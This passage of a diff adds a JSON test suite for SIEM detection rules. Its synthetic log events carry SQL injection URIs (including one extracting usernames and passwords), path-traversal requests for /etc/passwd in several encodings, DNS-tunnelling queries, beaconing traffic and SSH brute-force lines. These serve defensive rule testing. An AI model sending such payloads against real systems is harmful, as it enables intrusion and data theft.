+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100219"
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.143",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100219"
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.144",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100219"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/sshd-failed-password",
+  "differential": true,
+  "events": [
+   {
+    "log": "Nov 30 17:29:14 srv-ssh01 sshd[2211]: Failed password for quantri from 10.66.0.200 port 44312 ssh2",
+    "log_format": "syslog",
+    "location": "/mo-phong/logs/auth.log",
+    "expect": {
+     "rule": "5760"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/sshd-brute-force-correlation",
+  "differential": true,
+  "events": [
+   {
+    "log": "Nov 30 17:29:14 srv-ssh01 sshd[2211]: Failed password for quantri from 10.66.0.200 port 44312 ssh2",
+    "log_format": "syslog",
+    "location": "/mo-phong/logs/auth.log",
+    "repeat": 7,
+    "expect_all": {
+     "rule": "5760"
+    }
+   },
+   {
+    "log": "Nov 30 17:29:14 srv-ssh01 sshd[2211]: Failed password for quantri from 10.66.0.200 port 44312 ssh2",
+    "log_format": "syslog",
+    "location": "/mo-phong/logs/auth.log",
+    "repeat": 1,
+    "expect": {
+     "rule": "5763"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/sshd-accepted-password",
+  "differential": true,
+  "events": [
+   {
+    "log": "Nov 30 17:29:14 srv-ssh01 sshd[2211]: Accepted password for quantri from 10.66.0.200 port 44398 ssh2",
+    "log_format": "syslog",
+    "location": "/mo-phong/logs/auth.log",
+    "expect": {
+     "rule": "5715"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/sshd-invalid-user",
+  "differential": true,
+  "events": [
+   {
+    "log": "Nov 30 17:29:14 srv-ssh01 sshd[2211]: Invalid user admin from 10.66.0.200 port 44400",
+    "log_format": "syslog",
+    "location": "/mo-phong/logs/auth.log",
+    "expect": {
+     "rule": "5710"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s03/sqli-union-select-%20",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/products?id=7%20UNION%20SELECT%20null,version()--",
+     "user_agent": "sqlmap/1.8#stable (https://sqlmap.org)",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100213",
+     "level": 10,
+     "group": "vce_alert"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s03/sqli-union-select-plus",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/products?id=7+union+select+1,2",
+     "user_agent": "Mozilla/5.0",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100213"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s03/sqli-union-comment-bypass",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/products?id=7/**/UNION/**/SELECT/**/1",
+     "user_agent": "Mozilla/5.0",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100213"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s03/sqlmap-ua-without-union",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/products?id=7%27",
+     "user_agent": "sqlmap/1.8#stable (https://sqlmap.org)",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100215",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "s03/benign-uri-mentioning-union",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/tin-tuc/european-union-selection",
+     "user_agent": "Mozilla/5.0",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100203",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "s03/nginx-sqli",
+  "differential": true,
+  "events": [
+   {
+    "log": "10.66.0.200 - - [30/Nov/2026:17:29:14 +0000] \"GET /products?id=7%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1\" 200 612 \"-\" \"sqlmap/1.8#stable (https://sqlmap.org)\"",
+    "log_format": "syslog",
+    "location": "/mo-phong/logs/access.log"
+   }
+  ]
+ },
+ {
+  "name": "s04/traversal-dotdot",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/download?file=../../etc/passwd",
+     "user_agent": "Mozilla/5.0",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100214",
+     "level": 10,
+     "group": "vce_alert"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s04/traversal-encoded-slash",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/download?file=..%2f..%2f..%2fetc%2fpasswd",
+     "user_agent": "Mozilla/5.0",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100214"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s04/traversal-fully-encoded",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/download?file=%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+     "user_agent": "Mozilla/5.0",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100214"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s04/traversal-dotdot-doubleslash",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/download?file=....//....//....//etc/passwd",
+     "user_agent": "Mozilla/5.0",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100214"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s04/benign-download",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/download?file=report.pdf",
+     "user_agent": "Mozilla/5.0",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100203"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s04/nginx-traversal",
+  "differential": true,
+  "events": [
+   {
+    "log": "10.66.0.200 - - [30/Nov/2026:17:29:14 +0000] \"GET /download?file=../../etc/passwd HTTP/1.1\" 200 612 \"-\" \"Mozilla/5.0\"",
+    "log_format": "syslog",
+    "location": "/mo-phong/logs/access.log"
+   }
+  ]
+ },
+ {
+  "name": "s05/dns-tunnel-50-char-label",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "dns",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 53000,
+     "id_resp_h": "10.66.0.20",
+     "id_resp_p": 53,
+     "proto": "udp",
+     "query": "1.ifaxsicdifaqfiqkjauqsdjimauwrsrcfaudfgiqoqqcy.exfil.badcorp.test",
+     "qtype_name": "A",
+     "rcode_name": "NOERROR"
+    },
+    "location": "/vce-logs/zeek/dns.log",
+    "expect": {
+     "rule": "100212",
+     "level": 10,
+     "group": "vce_alert"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s05/dns-39-char-label-not-tunnel",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "dns",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 53000,
+     "id_resp_h": "10.66.0.20",
+     "id_resp_p": 53,
+     "proto": "udp",
+     "query": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.corp.test",
+     "qtype_name": "A",
+     "rcode_name": "NOERROR"
+    },
+    "location": "/vce-logs/zeek/dns.log",
+    "expect": {
+     "rule": "100202"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s05/dns-tunnel-case-insensitive (Zeek đã hạ chữ thường; phòng khi nguồn khác không hạ)",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "dns",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 53000,
+     "id_resp_h": "10.66.0.20",
+     "id_resp_p": 53,
+     "proto": "udp",
+     "query": "1.IFAXSICDIFAQFIQKJAUQSDJIMAUWRSRCFAUDFGIQOQQCY.exfil.badcorp.test",
+     "qtype_name": "A",
+     "rcode_name": "NOERROR"
+    },
+    "location": "/vce-logs/zeek/dns.log",
+    "expect": {
+     "rule": "100212",
+     "level": 10
+    }
+   }
+  ]
+ },
+ {
+  "name": "s06/beaconbot-single",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.201",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.201",
+     "uri": "/gate.php?id=KT-PC07&seq=1",
+     "user_agent": "BeaconBot/1.0 (beacon)",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100216",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "s06/beaconbot-beacon-correlation",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.201",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.201",
+     "uri": "/gate.php?id=KT-PC07&seq=1",
+     "user_agent": "BeaconBot/1.0 (beacon)",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect_all": {
+     "not_rule": [
+      "100217"
+     ]
+    },
+    "repeat": 4
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.201",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.201",
+     "uri": "/gate.php?id=KT-PC07&seq=5",
+     "user_agent": "BeaconBot/1.0 (beacon)",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect": {
+     "rule": "100217",
+     "level": 12,
+     "group": "vce_alert"
+    }
+   }
+  ]
+ },
+ {
+  "name": "baseline/employee-browsing",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "http",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 41234,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "method": "GET",
+     "host": "10.66.0.10",
+     "uri": "/tin-tuc",
+     "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+     "status_code": 200,
+     "trans_depth": 1
+    },
+    "location": "/vce-logs/zeek/http.log",
+    "expect_all": {
+     "not_rule": [
+      "100213",
+      "100214",
+      "100215",
+      "100216"
+     ]
+    },
+    "repeat": 3
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "dns",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 53000,
+     "id_resp_h": "10.66.0.20",
+     "id_resp_p": 53,
+     "proto": "udp",
+     "query": "intranet.corp.test",
+     "qtype_name": "A",
+     "rcode_name": "NOERROR"
+    },
+    "location": "/vce-logs/zeek/dns.log",
+    "expect_all": {
+     "not_rule": [
+      "100212"
+     ]
+    },
+    "repeat": 3
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-redact-password-100402",
+  "events": [
+   {
+    "fixture": "api-redact-password",
+    "expect": {
+     "rule": "100402",
+     "level": 7,
+     "group": "ai_redacted"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-block-toimat-100404",
+  "events": [
+   {
+    "fixture": "api-block-toimat",
+    "expect": {
+     "rule": "100404",
+     "level": 13,
+     "group": "ai_blocked"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-auth-failed-100406",
+  "events": [
+   {
+    "fixture": "api-auth-failed",
+    "expect": {
+     "rule": "100406",
+     "level": 6
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-redact-password-100412",
+  "events": [
+   {
+    "fixture": "web-redact-password",
+    "expect": {
+     "rule": "100412",
+     "level": 7,
+     "group": "ai_web"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-block-mat-100413",
+  "events": [
+   {
+    "fixture": "web-block-mat",
+    "expect": {
+     "rule": "100413",
+     "level": 10,
+     "group": "ai_violation",
+     "desc": "gửi câu hỏi lên claude\\.ai"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-block-toimat-100414",
+  "events": [
+   {
+    "fixture": "web-block-toimat",
+    "expect": {
+     "rule": "100414",
+     "level": 13,
+     "group": "data_guard"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-block-fingerprint-toimat-100414",
+  "events": [
+   {
+    "fixture": "web-block-fingerprint",
+    "expect": {
+     "rule": "100414",
+     "level": 13
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-site-blocked-100415",
+  "events": [
+   {
+    "fixture": "web-site-blocked",
+    "expect": {
+     "rule": "100415",
+     "level": 6,
+     "group": "ai_blocked",
+     "desc": "trang AI không được phép$"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-activity-blocked-site-100417",
+  "events": [
+   {
+    "fixture": "web-activity-blocked-site",
+    "expect": {
+     "rule": "100417",
+     "level": 7
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-gateway-unreachable-100418",
+  "events": [
+   {
+    "fixture": "web-activity-unreachable",
+    "expect": {
+     "rule": "100418",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-auth-failed-100406",
+  "events": [
+   {
+    "fixture": "web-auth-failed",
+    "expect": {
+     "rule": "100406",
+     "level": 6
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/usage-100409",
+  "events": [
+   {
+    "fixture": "usage",
+    "expect": {
+     "rule": "100409",
+     "level": 2
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-repeated-blocks-same-user-100419",
+  "events": [
+   {
+    "fixture": "web-block-mat",
+    "repeat": 4,
+    "expect_all": {
+     "rule": "100413",
+     "not_rule": [
+      "100419"
+     ]
+    }
+   },
+   {
+    "fixture": "web-block-mat",
+    "expect": {
+     "rule": "100419",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-blocks-do-not-feed-api-correlation-100408",
+  "events": [
+   {
+    "fixture": "web-block-mat",
+    "repeat": 5,
+    "expect_all": {
+     "not_rule": [
+      "100408"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-auth-bruteforce-100407",
+  "events": [
+   {
+    "fixture": "api-auth-failed",
+    "repeat": 7,
+    "expect_all": {
+     "rule": "100406"
+    }
+   },
+   {
+    "fixture": "api-auth-failed",
+    "expect": {
+     "rule": "100407",
+     "level": 10
+    }
+   }
+  ]
+ },
+ {
+  "name": "vi/sshd-connection-reset-tieng-viet",
+  "differential": true,
+  "events": [
+   {
+    "log": "Nov 30 17:30:02 srv-ssh01 sshd[2290]: Connection reset by 10.66.0.200 port 50122 [preauth]",
+    "log_format": "syslog",
+    "location": "/mo-phong/logs/auth.log",
+    "expect": {
+     "rule": "5762",
+     "desc": "^sshd: kết nối bị đặt lại"
+    }
+   }
+  ]
+ },
+ {
+  "name": "vce-audit/xem-trang",
+  "events": [
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"admin\", \"admin\": true, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/overview\", \"kind\": \"xem\", \"action\": \"Xem Tổng quan\", \"target\": \"\", \"detail\": \"\", \"status\": 200, \"result\": \"thanh_cong\", \"ms\": 12, \"count\": 7}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect": {
+     "rule": "100601",
+     "level": 3,
+     "group": "vncybereye_audit",
+     "desc": "admin — Xem Tổng quan"
+    }
+   }
+  ]
+ },
+ {
+  "name": "vce-audit/dang-nhap-thanh-cong",
+  "events": [
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"admin\", \"admin\": true, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/auth/login\", \"kind\": \"dang_nhap\", \"action\": \"Đăng nhập thành công\", \"target\": \"\", \"detail\": \"\", \"status\": 200, \"result\": \"thanh_cong\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect": {
+     "rule": "100602",
+     "level": 3,
+     "desc": "Đăng nhập thành công từ 203.0.113.7"
+    }
+   }
+  ]
+ },
+ {
+  "name": "vce-audit/do-mat-khau-dashboard",
+  "events": [
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"(chưa đăng nhập)\", \"admin\": false, \"roles\": [], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/auth/login\", \"kind\": \"dang_nhap\", \"action\": \"Đăng nhập thất bại\", \"target\": \"\", \"detail\": \"\", \"status\": 401, \"result\": \"chua_dang_nhap\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "rule": "100603",
+     "level": 5
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"(chưa đăng nhập)\", \"admin\": false, \"roles\": [], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/auth/login\", \"kind\": \"dang_nhap\", \"action\": \"Đăng nhập thất bại\", \"target\": \"\", \"detail\": \"\", \"status\": 401, \"result\": \"chua_dang_nhap\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "rule": "100603",
+     "level": 5
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"(chưa đăng nhập)\", \"admin\": false, \"roles\": [], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/auth/login\", \"kind\": \"dang_nhap\", \"action\": \"Đăng nhập thất bại\", \"target\": \"\", \"detail\": \"\", \"status\": 401, \"result\": \"chua_dang_nhap\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "rule": "100603",
+     "level": 5
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"(chưa đăng nhập)\", \"admin\": false, \"roles\": [], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/auth/login\", \"kind\": \"dang_nhap\", \"action\": \"Đăng nhập thất bại\", \"target\": \"\", \"detail\": \"\", \"status\": 401, \"result\": \"chua_dang_nhap\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "rule": "100603",
+     "level": 5
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"(chưa đăng nhập)\", \"admin\": false, \"roles\": [], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/auth/login\", \"kind\": \"dang_nhap\", \"action\": \"Đăng nhập thất bại\", \"target\": \"\", \"detail\": \"\", \"status\": 401, \"result\": \"chua_dang_nhap\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect": {
+     "rule": "100604",
+     "level": 10,
+     "group": "authentication_failures",
+     "desc": "nhiều lần đăng nhập dashboard thất bại từ 203.0.113.7"
+    }
+   }
+  ]
+ },
+ {
+  "name": "vce-audit/bi-tu-choi",
+  "events": [
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"soc_viewer\"], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/api/vncybereye/rules/file\", \"kind\": \"bao_mat\", \"action\": \"Sửa tệp quy tắc phát hiện\", \"target\": \"local_rules.xml\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect": {
+     "rule": "100607",
+     "level": 6,
+     "desc": "viewer bị từ chối khi Sửa tệp quy tắc phát hiện"
+    }
+   }
+  ]
+ },
+ {
+  "name": "vce-audit/do-quyen",
+  "events": [
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "not_rule": [
+      "100608"
+     ]
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "not_rule": [
+      "100608"
+     ]
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "not_rule": [
+      "100608"
+     ]
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "not_rule": [
+      "100608"
+     ]
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "not_rule": [
+      "100608"
+     ]
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "not_rule": [
+      "100608"
+     ]
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "not_rule": [
+      "100608"
+     ]
